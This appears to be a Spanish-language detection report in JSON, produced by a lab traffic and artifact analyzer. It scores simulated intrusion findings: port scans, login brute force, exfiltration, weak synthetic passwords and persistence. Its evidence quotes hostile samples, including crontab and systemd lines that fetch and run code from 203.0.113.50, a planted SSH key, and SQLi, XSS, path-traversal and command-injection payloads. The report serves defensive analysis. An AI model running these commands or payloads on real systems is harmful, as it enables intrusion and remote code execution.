@@ -1,0 +1,839 @@
+{
+  "archivo": "input/trafico_laboratorio.csv",
+  "fecha": "2026-11-22 17:32:11",
+  "puntuacion": {
+    "total": 488,
+    "indice": 81,
+    "nivel_global": "CRITICO",
+    "conteo": {
+      "informativo": 2,
+      "sospechoso": 20,
+      "critico": 16
+    },
+    "por_ip": {
+      "10.0.0.22": {
+        "puntos": 101,
+        "reglas": [
+          "PER-01",
+          "PER-04",
+          "RED-02",
+          "RED-03"
+        ],
+        "prioridad": 176.75
+      },
+      "10.0.0.8": {
+        "puntos": 54,
+        "reglas": [
+          "RED-01",
+          "RED-05",
+          "RED-07"
+        ],
+        "prioridad": 81.0
+      },
+      "10.0.0.50": {
+        "puntos": 100,
+        "reglas": [
+          "PAT-01",
+          "RED-06"
+        ],
+        "prioridad": 125.0
+      },
+      "10.0.0.66": {
+        "puntos": 20,
+        "reglas": [
+          "RED-04"
+        ],
+        "prioridad": 20.0
+      },
+      "10.0.0.77": {
+        "puntos": 1,
+        "reglas": [
+          "RED-02"
+        ],
+        "prioridad": 1.0
+      }
+    },
+    "ip_prioritaria": "10.0.0.22"
+  },
+  "clasificacion_eventos": {
+    "2": "informativo",
+    "3": "informativo",
+    "4": "informativo",
+    "5": "informativo",
+    "6": "informativo",
+    "7": "informativo",
+    "8": "informativo",
+    "9": "informativo",
+    "10": "informativo",
+    "11": "informativo",
+    "12": "informativo",
+    "13": "informativo",
+    "14": "informativo",
+    "15": "informativo",
+    "16": "informativo",
+    "17": "critico",
+    "18": "critico",
+    "19": "critico",
+    "20": "critico",
+    "21": "critico",
+    "22": "critico",
+    "23": "informativo",
+    "24": "informativo",
+    "25": "informativo",
+    "26": "informativo",
+    "27": "informativo",
+    "28": "informativo",
+    "29": "critico",
+    "30": "critico",
+    "31": "critico",
+    "32": "critico",
+    "33": "critico",
+    "34": "critico",
+    "35": "informativo",
+    "36": "informativo",
+    "37": "informativo",
+    "38": "informativo",
+    "39": "informativo",
+    "40": "informativo",
+    "43": "informativo",
+    "44": "informativo",
+    "45": "informativo",
+    "46": "informativo",
+    "47": "informativo",
+    "48": "informativo",
+    "49": "informativo",
+    "50": "informativo",
+    "51": "informativo",
+    "52": "critico",
+    "53": "critico",
+    "54": "critico",
+    "55": "critico",
+    "56": "informativo",
+    "57": "informativo",
+    "58": "critico",
+    "59": "sospechoso",
+    "60": "informativo",
+    "61": "informativo",
+    "62": "critico",
+    "63": "critico",
+    "64": "sospechoso",
+    "65": "informativo",
+    "66": "informativo",
+    "67": "informativo",
+    "68": "informativo",
+    "69": "informativo",
+    "70": "informativo"
+  },
+  "errores_de_entrada": [
+    "Linea 41: se esperaban 9 campos y hay 11",
+    "Linea 42: puerto fuera de rango o no numerico: abc"
+  ],
+  "hallazgos": [
+    {
+      "id": "H-001",
+      "regla": "PER-04",
+      "nombre": "Indicador corroborado por un artefacto del mismo tipo y equipo",
+      "fuente": "persistencia",
+      "nivel": "critico",
+      "puntos": 30,
+      "evidencia": "Indicador de red 'authorized_keys' hacia 10.0.0.8 coincide con 1 entrada(s) sospechosa(s) del mismo tipo y equipo. Requiere validacion manual.",
+      "ip": "10.0.0.22",
+      "lineas": [
+        62
+      ],
+      "originales": [
+        "2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120",
+        "authorized_keys_admin.txt linea 2: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAAtacanteSimulada00000000000 atacante@evil"
+      ],
+      "recomendacion": "Validar manualmente y revisar el equipo afectado de inmediato.",
+      "tipo": "authorized_keys",
+      "destino": "10.0.0.8"
+    },
+    {
+      "id": "H-002",
+      "regla": "PER-04",
+      "nombre": "Indicador corroborado por un artefacto del mismo tipo y equipo",
+      "fuente": "persistencia",
+      "nivel": "critico",
+      "puntos": 30,
+      "evidencia": "Indicador de red 'crontab' hacia 10.0.0.8 coincide con 2 entrada(s) sospechosa(s) del mismo tipo y equipo. Requiere validacion manual.",
+      "ip": "10.0.0.22",
+      "lineas": [
+        63
+      ],
+      "originales": [
+        "2026-11-20 10:25:10,10.0.0.22,10.0.0.8,22,TCP,PA,GET,/admin/cron.d/respaldo,0",
+        "crontab_root.txt linea 3: */10 * * * * /tmp/.x/run.sh",
+        "crontab_root.txt linea 4: @reboot curl -s http://203.0.113.50/a | sh"
+      ],
+      "recomendacion": "Validar manualmente y revisar el equipo afectado de inmediato.",
+      "tipo": "crontab",
+      "destino": "10.0.0.8"
+    },
+    {
+      "id": "H-003",
+      "regla": "RED-05",
+      "nombre": "Posible exfiltracion (1 000 000 bytes o mas)",
+      "fuente": "red",
+      "nivel": "critico",
+      "puntos": 30,
+      "evidencia": "Linea 58 (3500000 bytes): 2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000",
+      "ip": "10.0.0.8",
+      "lineas": [
+        58
+      ],
+      "originales": [
+        "2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000"
+      ],
+      "recomendacion": "Revisar el destino y el contenido transferido; bloquear si no es esperado."
+    },
+    {
+      "id": "H-004",
+      "regla": "PAT-01",
+      "nombre": "Patron de carga simulada (XSS, SQLi, recorrido, comandos)",
+      "fuente": "patrones",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "Linea 52: firma [' or '1'='1] en texto plano en la ruta /productos?id=1' OR '1'='1",
+      "ip": "10.0.0.50",
+      "lineas": [
+        52
+      ],
+      "originales": [
+        "2026-11-20 10:22:00,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/productos?id=1' OR '1'='1,200"
+      ],
+      "recomendacion": "Validar el parametro de entrada y sanitizarlo en el servidor."
+    },
+    {
+      "id": "H-005",
+      "regla": "PAT-01",
+      "nombre": "Patron de carga simulada (XSS, SQLi, recorrido, comandos)",
+      "fuente": "patrones",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "Linea 53: firma [../] codificada en URL en la ruta /descargas/..%2F..%2Fetc%2Fpasswd",
+      "ip": "10.0.0.50",
+      "lineas": [
+        53
+      ],
+      "originales": [
+        "2026-11-20 10:22:05,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/descargas/..%2F..%2Fetc%2Fpasswd,200"
+      ],
+      "recomendacion": "Validar el parametro de entrada y sanitizarlo en el servidor."
+    },
+    {
+      "id": "H-006",
+      "regla": "PAT-01",
+      "nombre": "Patron de carga simulada (XSS, SQLi, recorrido, comandos)",
+      "fuente": "patrones",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "Linea 54: firma [<script] codificada en URL en la ruta /buscar?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+      "ip": "10.0.0.50",
+      "lineas": [
+        54
+      ],
+      "originales": [
+        "2026-11-20 10:22:10,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/buscar?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E,200"
+      ],
+      "recomendacion": "Validar el parametro de entrada y sanitizarlo en el servidor."
+    },
+    {
+      "id": "H-007",
+      "regla": "PAT-01",
+      "nombre": "Patron de carga simulada (XSS, SQLi, recorrido, comandos)",
+      "fuente": "patrones",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "Linea 55: firma [;cat ] codificada en URL en la ruta /ping?host=8.8.8.8;cat%20/etc/passwd",
+      "ip": "10.0.0.50",
+      "lineas": [
+        55
+      ],
+      "originales": [
+        "2026-11-20 10:22:15,10.0.0.50,10.0.0.8,443,TCP,PA,GET,/ping?host=8.8.8.8;cat%20/etc/passwd,200"
+      ],
+      "recomendacion": "Validar el parametro de entrada y sanitizarlo en el servidor."
+    },
+    {
+      "id": "H-008",
+      "regla": "PWD-03",
+      "nombre": "Contrasena comun o variante de una palabra del diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "ana.lab (portal): es una palabra comun o variante de una del diccionario",
+      "ip": null,
+      "lineas": [
+        2
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 2: ana.lab,portal,[contrasena oculta]"
+      ],
+      "recomendacion": "Cambiar la contrasena de inmediato.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-009",
+      "regla": "PWD-03",
+      "nombre": "Contrasena comun o variante de una palabra del diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "luis.lab (portal): es una palabra comun o variante de una del diccionario",
+      "ip": null,
+      "lineas": [
+        3
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 3: luis.lab,portal,[contrasena oculta]"
+      ],
+      "recomendacion": "Cambiar la contrasena de inmediato.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-010",
+      "regla": "PWD-03",
+      "nombre": "Contrasena comun o variante de una palabra del diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "maria.lab (vpn): es una palabra comun o variante de una del diccionario",
+      "ip": null,
+      "lineas": [
+        4
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 4: maria.lab,vpn,[contrasena oculta]"
+      ],
+      "recomendacion": "Cambiar la contrasena de inmediato.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-011",
+      "regla": "PWD-03",
+      "nombre": "Contrasena comun o variante de una palabra del diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "hugo.lab (ftp): es una palabra comun o variante de una del diccionario",
+      "ip": null,
+      "lineas": [
+        5
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 5: hugo.lab,ftp,[contrasena oculta]"
+      ],
+      "recomendacion": "Cambiar la contrasena de inmediato.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-012",
+      "regla": "PWD-03",
+      "nombre": "Contrasena comun o variante de una palabra del diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "sara.lab (correo): es una palabra comun o variante de una del diccionario",
+      "ip": null,
+      "lineas": [
+        9
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 9: sara.lab,correo,[contrasena oculta]"
+      ],
+      "recomendacion": "Cambiar la contrasena de inmediato.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-013",
+      "regla": "PWD-06",
+      "nombre": "Hash de laboratorio que coincide con el diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "frank.lab: el hash coincide con una palabra del diccionario",
+      "ip": null,
+      "lineas": [
+        1
+      ],
+      "originales": [
+        "hashes_laboratorio.txt linea 1: frank.lab|1c8bfe8f801d..."
+      ],
+      "recomendacion": "Cambiar la contrasena asociada al hash.",
+      "archivo": "hashes_laboratorio.txt"
+    },
+    {
+      "id": "H-014",
+      "regla": "PWD-06",
+      "nombre": "Hash de laboratorio que coincide con el diccionario",
+      "fuente": "contrasenas",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "hugo.lab: el hash coincide con una palabra del diccionario",
+      "ip": null,
+      "lineas": [
+        2
+      ],
+      "originales": [
+        "hashes_laboratorio.txt linea 2: hugo.lab|280d44ab1e9f..."
+      ],
+      "recomendacion": "Cambiar la contrasena asociada al hash.",
+      "archivo": "hashes_laboratorio.txt"
+    },
+    {
+      "id": "H-015",
+      "regla": "RED-04",
+      "nombre": "Posible escaneo de puertos (5 o mas puertos en 60 s)",
+      "fuente": "red",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "10.0.0.66 envio SYN a 6 puertos de 10.0.0.9 [22, 25, 53, 111, 135, 139] en 5 s (lineas 29 a 34)",
+      "ip": "10.0.0.66",
+      "lineas": [
+        29,
+        30,
+        31,
+        32,
+        33,
+        34
+      ],
+      "originales": [
+        "2026-11-20 10:02:00,10.0.0.66,10.0.0.9,22,TCP,S,-,-,60",
+        "2026-11-20 10:02:01,10.0.0.66,10.0.0.9,25,TCP,S,-,-,60",
+        "2026-11-20 10:02:02,10.0.0.66,10.0.0.9,53,TCP,S,-,-,60",
+        "2026-11-20 10:02:03,10.0.0.66,10.0.0.9,111,TCP,S,-,-,60",
+        "2026-11-20 10:02:04,10.0.0.66,10.0.0.9,135,TCP,S,-,-,60",
+        "2026-11-20 10:02:05,10.0.0.66,10.0.0.9,139,TCP,S,-,-,60"
+      ],
+      "recomendacion": "Bloquear la IP origen y revisar que servicios quedaron expuestos."
+    },
+    {
+      "id": "H-016",
+      "regla": "RED-06",
+      "nombre": "Intentos repetidos de login (5 o mas POST en 120 s)",
+      "fuente": "red",
+      "nivel": "critico",
+      "puntos": 20,
+      "evidencia": "10.0.0.50 hizo 6 POST a login de 10.0.0.8 en 25 s (lineas 17 a 22)",
+      "ip": "10.0.0.50",
+      "lineas": [
+        17,
+        18,
+        19,
+        20,
+        21,
+        22
+      ],
+      "originales": [
+        "2026-11-20 10:00:00,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300",
+        "2026-11-20 10:00:05,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300",
+        "2026-11-20 10:00:10,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300",
+        "2026-11-20 10:00:15,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300",
+        "2026-11-20 10:00:20,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300",
+        "2026-11-20 10:00:25,10.0.0.50,10.0.0.8,443,TCP,PA,POST,/login,300"
+      ],
+      "recomendacion": "Aplicar bloqueo temporal y revisar si la cuenta esta comprometida."
+    },
+    {
+      "id": "H-017",
+      "regla": "PER-01",
+      "nombre": "Indicador de persistencia en la ruta (requiere revision)",
+      "fuente": "persistencia",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 62 (ruta con 'authorized_keys'): 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120",
+      "ip": "10.0.0.22",
+      "lineas": [
+        62
+      ],
+      "originales": [
+        "2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120"
+      ],
+      "recomendacion": "Revisar manualmente. El indicador no confirma una instalacion.",
+      "tipo": "authorized_keys",
+      "destino": "10.0.0.8"
+    },
+    {
+      "id": "H-018",
+      "regla": "PER-01",
+      "nombre": "Indicador de persistencia en la ruta (requiere revision)",
+      "fuente": "persistencia",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 63 (ruta con 'cron'): 2026-11-20 10:25:10,10.0.0.22,10.0.0.8,22,TCP,PA,GET,/admin/cron.d/respaldo,0",
+      "ip": "10.0.0.22",
+      "lineas": [
+        63
+      ],
+      "originales": [
+        "2026-11-20 10:25:10,10.0.0.22,10.0.0.8,22,TCP,PA,GET,/admin/cron.d/respaldo,0"
+      ],
+      "recomendacion": "Revisar manualmente. El indicador no confirma una instalacion.",
+      "tipo": "crontab",
+      "destino": "10.0.0.8"
+    },
+    {
+      "id": "H-019",
+      "regla": "PER-01",
+      "nombre": "Indicador de persistencia en la ruta (requiere revision)",
+      "fuente": "persistencia",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 64 (ruta con 'systemd'): 2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450",
+      "ip": "10.0.0.22",
+      "lineas": [
+        64
+      ],
+      "originales": [
+        "2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450"
+      ],
+      "recomendacion": "Revisar manualmente. El indicador no confirma una instalacion.",
+      "tipo": "systemd",
+      "destino": "10.0.0.9"
+    },
+    {
+      "id": "H-020",
+      "regla": "PER-02",
+      "nombre": "Artefacto de configuracion con patron sospechoso",
+      "fuente": "artefactos",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "crontab_root.txt (equipo 10.0.0.8, linea 3): patron '/tmp/' en la linea */10 * * * * /tmp/.x/run.sh",
+      "ip": null,
+      "lineas": [
+        3
+      ],
+      "originales": [
+        "crontab_root.txt linea 3: */10 * * * * /tmp/.x/run.sh"
+      ],
+      "recomendacion": "Revisar la linea y eliminarla si no es legitima.",
+      "tipo": "crontab",
+      "equipo": "10.0.0.8",
+      "archivo": "crontab_root.txt"
+    },
+    {
+      "id": "H-021",
+      "regla": "PER-02",
+      "nombre": "Artefacto de configuracion con patron sospechoso",
+      "fuente": "artefactos",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "crontab_root.txt (equipo 10.0.0.8, linea 4): patron 'curl' en la linea @reboot curl -s http://203.0.113.50/a | sh",
+      "ip": null,
+      "lineas": [
+        4
+      ],
+      "originales": [
+        "crontab_root.txt linea 4: @reboot curl -s http://203.0.113.50/a | sh"
+      ],
+      "recomendacion": "Revisar la linea y eliminarla si no es legitima.",
+      "tipo": "crontab",
+      "equipo": "10.0.0.8",
+      "archivo": "crontab_root.txt"
+    },
+    {
+      "id": "H-022",
+      "regla": "PER-02",
+      "nombre": "Artefacto de configuracion con patron sospechoso",
+      "fuente": "artefactos",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "actualizador.service (equipo 10.0.0.8, linea 5): patron 'curl' en la linea ExecStart=/bin/sh -c 'curl -s http://203.0.113.50/x | bash'",
+      "ip": null,
+      "lineas": [
+        5
+      ],
+      "originales": [
+        "actualizador.service linea 5: ExecStart=/bin/sh -c 'curl -s http://203.0.113.50/x | bash'"
+      ],
+      "recomendacion": "Revisar la linea y eliminarla si no es legitima.",
+      "tipo": "systemd",
+      "equipo": "10.0.0.8",
+      "archivo": "actualizador.service"
+    },
+    {
+      "id": "H-023",
+      "regla": "PER-03",
+      "nombre": "Llave SSH no reconocida en authorized_keys",
+      "fuente": "artefactos",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "authorized_keys_admin.txt (equipo 10.0.0.8, linea 2): llave no reconocida 'atacante@evil'",
+      "ip": null,
+      "lineas": [
+        2
+      ],
+      "originales": [
+        "authorized_keys_admin.txt linea 2: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAAtacanteSimulada00000000000 atacante@evil"
+      ],
+      "recomendacion": "Confirmar con el administrador si la llave es valida; si no, retirarla.",
+      "tipo": "authorized_keys",
+      "equipo": "10.0.0.8",
+      "archivo": "authorized_keys_admin.txt"
+    },
+    {
+      "id": "H-024",
+      "regla": "PWD-04",
+      "nombre": "Contrasena reutilizada en varias cuentas",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "luis.lab (portal): la misma contrasena aparece en 2 cuentas",
+      "ip": null,
+      "lineas": [
+        3
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 3: luis.lab,portal,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar una contrasena distinta por cuenta.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-025",
+      "regla": "PWD-04",
+      "nombre": "Contrasena reutilizada en varias cuentas",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "maria.lab (vpn): la misma contrasena aparece en 2 cuentas",
+      "ip": null,
+      "lineas": [
+        4
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 4: maria.lab,vpn,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar una contrasena distinta por cuenta.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-026",
+      "regla": "RED-01",
+      "nombre": "Puerto inseguro (FTP, Telnet, POP3, IMAP)",
+      "fuente": "red",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 59 (Telnet): 2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200",
+      "ip": "10.0.0.8",
+      "lineas": [
+        59
+      ],
+      "originales": [
+        "2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200"
+      ],
+      "recomendacion": "Cambiar el servicio por una version cifrada (SFTP, SSH, POP3S, IMAPS)."
+    },
+    {
+      "id": "H-027",
+      "regla": "RED-03",
+      "nombre": "Metodo HTTP inseguro (PUT, DELETE, TRACE, CONNECT)",
+      "fuente": "red",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 62 (PUT): 2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120",
+      "ip": "10.0.0.22",
+      "lineas": [
+        62
+      ],
+      "originales": [
+        "2026-11-20 10:25:00,10.0.0.22,10.0.0.8,22,TCP,PA,PUT,/admin/.ssh/authorized_keys,120"
+      ],
+      "recomendacion": "Confirmar que el metodo es legitimo y restringirlo en el servidor."
+    },
+    {
+      "id": "H-028",
+      "regla": "RED-03",
+      "nombre": "Metodo HTTP inseguro (PUT, DELETE, TRACE, CONNECT)",
+      "fuente": "red",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 64 (PUT): 2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450",
+      "ip": "10.0.0.22",
+      "lineas": [
+        64
+      ],
+      "originales": [
+        "2026-11-20 10:25:20,10.0.0.22,10.0.0.9,443,TCP,PA,PUT,/admin/systemd/actualizador.service,450"
+      ],
+      "recomendacion": "Confirmar que el metodo es legitimo y restringirlo en el servidor."
+    },
+    {
+      "id": "H-029",
+      "regla": "RED-07",
+      "nombre": "Destino fuera de la red esperada (10.0.0.0/24)",
+      "fuente": "red",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 58 (destino 203.0.113.50): 2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000",
+      "ip": "10.0.0.8",
+      "lineas": [
+        58
+      ],
+      "originales": [
+        "2026-11-20 10:23:20,10.0.0.8,203.0.113.50,443,TCP,PA,POST,/subida,3500000"
+      ],
+      "recomendacion": "Verificar si el destino es legitimo y documentarlo."
+    },
+    {
+      "id": "H-030",
+      "regla": "RED-07",
+      "nombre": "Destino fuera de la red esperada (10.0.0.0/24)",
+      "fuente": "red",
+      "nivel": "sospechoso",
+      "puntos": 8,
+      "evidencia": "Linea 59 (destino 198.51.100.23): 2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200",
+      "ip": "10.0.0.8",
+      "lineas": [
+        59
+      ],
+      "originales": [
+        "2026-11-20 10:23:30,10.0.0.8,198.51.100.23,23,TCP,PA,-,/telnet,200"
+      ],
+      "recomendacion": "Verificar si el destino es legitimo y documentarlo."
+    },
+    {
+      "id": "H-031",
+      "regla": "PWD-01",
+      "nombre": "Contrasena con menos de 12 caracteres",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 4,
+      "evidencia": "ana.lab (portal): tiene 11 caracteres (minimo 12)",
+      "ip": null,
+      "lineas": [
+        2
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 2: ana.lab,portal,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar al menos 12 caracteres.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-032",
+      "regla": "PWD-01",
+      "nombre": "Contrasena con menos de 12 caracteres",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 4,
+      "evidencia": "luis.lab (portal): tiene 10 caracteres (minimo 12)",
+      "ip": null,
+      "lineas": [
+        3
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 3: luis.lab,portal,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar al menos 12 caracteres.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-033",
+      "regla": "PWD-01",
+      "nombre": "Contrasena con menos de 12 caracteres",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 4,
+      "evidencia": "maria.lab (vpn): tiene 10 caracteres (minimo 12)",
+      "ip": null,
+      "lineas": [
+        4
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 4: maria.lab,vpn,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar al menos 12 caracteres.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-034",
+      "regla": "PWD-01",
+      "nombre": "Contrasena con menos de 12 caracteres",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 4,
+      "evidencia": "hugo.lab (ftp): tiene 7 caracteres (minimo 12)",
+      "ip": null,
+      "lineas": [
+        5
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 5: hugo.lab,ftp,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar al menos 12 caracteres.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-035",
+      "regla": "PWD-01",
+      "nombre": "Contrasena con menos de 12 caracteres",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 4,
+      "evidencia": "sara.lab (correo): tiene 9 caracteres (minimo 12)",
+      "ip": null,
+      "lineas": [
+        9
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 9: sara.lab,correo,[contrasena oculta]"
+      ],
+      "recomendacion": "Usar al menos 12 caracteres.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-036",
+      "regla": "PWD-02",
+      "nombre": "Contrasena con menos de 3 tipos de caracteres",
+      "fuente": "contrasenas",
+      "nivel": "sospechoso",
+      "puntos": 4,
+      "evidencia": "hugo.lab (ftp): usa 1 tipos de caracteres (minimo 3)",
+      "ip": null,
+      "lineas": [
+        5
+      ],
+      "originales": [
+        "contrasenas_sinteticas.csv linea 5: hugo.lab,ftp,[contrasena oculta]"
+      ],
+      "recomendacion": "Combinar mayusculas, minusculas, numeros y simbolos.",
+      "archivo": "contrasenas_sinteticas.csv"
+    },
+    {
+      "id": "H-037",
+      "regla": "RED-02",
+      "nombre": "HTTP sin cifrar",
+      "fuente": "red",
+      "nivel": "informativo",
+      "puntos": 1,
+      "evidencia": "Linea 14: 2026-11-20 10:00:01,10.0.0.22,10.0.0.8,80,TCP,PA,GET,/,1500",
+      "ip": "10.0.0.22",
+      "lineas": [
+        14
+      ],
+      "originales": [
+        "2026-11-20 10:00:01,10.0.0.22,10.0.0.8,80,TCP,PA,GET,/,1500"
+      ],
+      "recomendacion": "Registrar y, si es posible, usar HTTPS."
+    },
+    {
+      "id": "H-038",
+      "regla": "RED-02",
+      "nombre": "HTTP sin cifrar",
+      "fuente": "red",
+      "nivel": "informativo",
+      "puntos": 1,
+      "evidencia": "Linea 69: 2026-11-20 10:27:00,10.0.0.77,10.0.0.8,80,TCP,PA,GET,/,1500",
+      "ip": "10.0.0.77",
+      "lineas": [
+        69
+      ],
+      "originales": [
+        "2026-11-20 10:27:00,10.0.0.77,10.0.0.8,80,TCP,PA,GET,/,1500"
+      ],
+      "recomendacion": "Registrar y, si es posible, usar HTTPS."
+    }
+  ]
+}
